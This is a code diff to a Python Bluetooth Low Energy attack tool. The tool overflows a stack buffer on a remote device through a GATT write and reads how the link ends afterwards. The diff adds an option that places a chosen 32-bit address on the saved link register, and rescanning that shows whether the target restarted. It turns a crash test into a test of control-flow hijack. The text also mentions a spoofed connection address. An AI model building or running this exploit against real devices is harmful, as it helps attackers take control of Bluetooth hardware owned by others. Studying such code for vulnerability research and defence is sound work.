@@ -38,6 +38,7 @@ Addresses are supplied on the command line; none are compiled in.
 from __future__ import annotations
 
 import argparse
+import struct
 import sys
 import time
 from queue import Empty, Queue
@@ -127,6 +128,8 @@ class Remote(BLEDriverObserver):
                  att_mtu: int = ATT_MTU) -> None:
         self.port = port
         self.att_mtu = att_mtu
+        self.last_disconnect = "no disconnect seen"
+        self.seen_again = False
         self.driver = BLEDriver(serial_port=port, baud_rate=baud)
         self.driver.observer_register(self)
         self.conn_handle: int | None = None
@@ -204,6 +207,9 @@ class Remote(BLEDriverObserver):
 
     def on_gap_evt_disconnected(self, ble_driver, conn_handle, reason):
         self.conn_handle = None
+        # How the link ended, and how long it took, separate a part that reset
+        # from one that hung until the supervision timeout.
+        self.last_disconnect = f"{reason} at {self.elapsed():.3f}s"
         self.say(f"disconnected by peer: {reason}")
         text = str(reason)
         if "remote_user_terminated" in text:
@@ -445,7 +451,12 @@ class Remote(BLEDriverObserver):
         return True
 
     def settle(self, seconds: float) -> None:
-        """Wait past the supervision timeout and report how the link ended."""
+        """Wait past the supervision timeout and report how the link ended.
+
+        After the link goes, keep scanning for the rest of the window. A part
+        that reset starts advertising again quickly; one that hung does not
+        come back at all.
+        """
         deadline = time.time() + seconds
         while time.time() < deadline and self.conn_handle is not None:
             time.sleep(0.1)
@@ -453,6 +464,26 @@ class Remote(BLEDriverObserver):
             print(f"  link down within {seconds:.0f}s")
         else:
             print(f"  link still present after {seconds:.0f}s")
+            return
+        self.peer = None
+        try:
+            self.driver.ble_gap_scan_start(
+                scan_params=BLEGapScanParams(interval_ms=100, window_ms=100,
+                                             timeout_s=int(max(2, seconds))))
+        except Exception as exc:
+            self.vsay(1, f"rescan failed: {exc}")
+            return
+        while time.time() < deadline and self.peer is None:
+            time.sleep(0.05)
+        try:
+            self.driver.ble_gap_scan_stop()
+        except Exception:
+            pass
+        if self.peer is not None:
+            self.seen_again = True
+            print("  the remote advertised again, so it restarted")
+        else:
+            print("  the remote did not advertise again in the window")
 
     def connect(self, timeout: float, spoof: str | None) -> bool:
         if spoof:
@@ -591,6 +622,13 @@ def main() -> int:
     ap.add_argument("--overflow-bytes", type=int, default=BUFFER_BYTES + 1,
                     help="length of the value that reaches the saved link "
                          "register")
+    ap.add_argument("--lr", type=lambda x: int(x, 0), default=None,
+                    metavar="ADDR",
+                    help="place this 32-bit value on the saved link register "
+                         "instead of filler, so the outcome can be compared "
+                         "across chosen addresses. A crash alone does not show "
+                         "the bytes reach the program counter; a difference "
+                         "between two addresses does")
     ap.add_argument("--settle", type=float, default=9.0,
                     help="seconds to watch the link after the overflow; must "
                          "exceed the 6 s supervision timeout")
@@ -633,8 +671,17 @@ def main() -> int:
                "link register")
         print(f"  bytes {RETURN_SLOT[0]}..{RETURN_SLOT[1]} of the value are at "
               "the position of the saved link register.")
-        err = send(remote, args.handle, bytes([FILLER]) * args.overflow_bytes,
-                   args.path)
+        payload = bytearray([FILLER]) * args.overflow_bytes
+        if args.lr is not None:
+            lo, hi = RETURN_SLOT[0], RETURN_SLOT[1] + 1
+            if len(payload) < hi:
+                print(f"  --lr needs at least {hi} bytes; raise "
+                      f"--overflow-bytes.")
+                return 1
+            payload[lo:hi] = struct.pack("<I", args.lr & 0xFFFFFFFF)
+            print(f"  bytes {lo}..{hi - 1} carry 0x{args.lr:08X}, "
+                  f"little-endian {payload[lo:hi].hex(' ')}")
+        err = send(remote, args.handle, bytes(payload), args.path)
         print(f"  {args.path}: {err or 'accepted'}")
         alive_after_overflow = remote.liveness(f"after {args.overflow_bytes} bytes")
         print("")
@@ -649,6 +696,12 @@ def main() -> int:
           f"{'remote answers' if alive_after_safe else 'remote stopped'}")
     print(f"  {args.overflow_bytes:>3d} bytes          "
           f"{'remote answers' if alive_after_overflow else 'remote stopped'}")
+    if args.lr is not None:
+        print(f"  saved LR          0x{args.lr:08X}")
+        print(f"  link ended as     {remote.last_disconnect}")
+        print(f"  readvertised      "
+              f"{'yes' if remote.seen_again else 'no'} within "
+              f"{args.settle:.0f}s")
     if alive_after_safe and alive_after_overflow is False:
         print("")
         print("  The boundary sits where the frame at 0x00C40C predicts: "
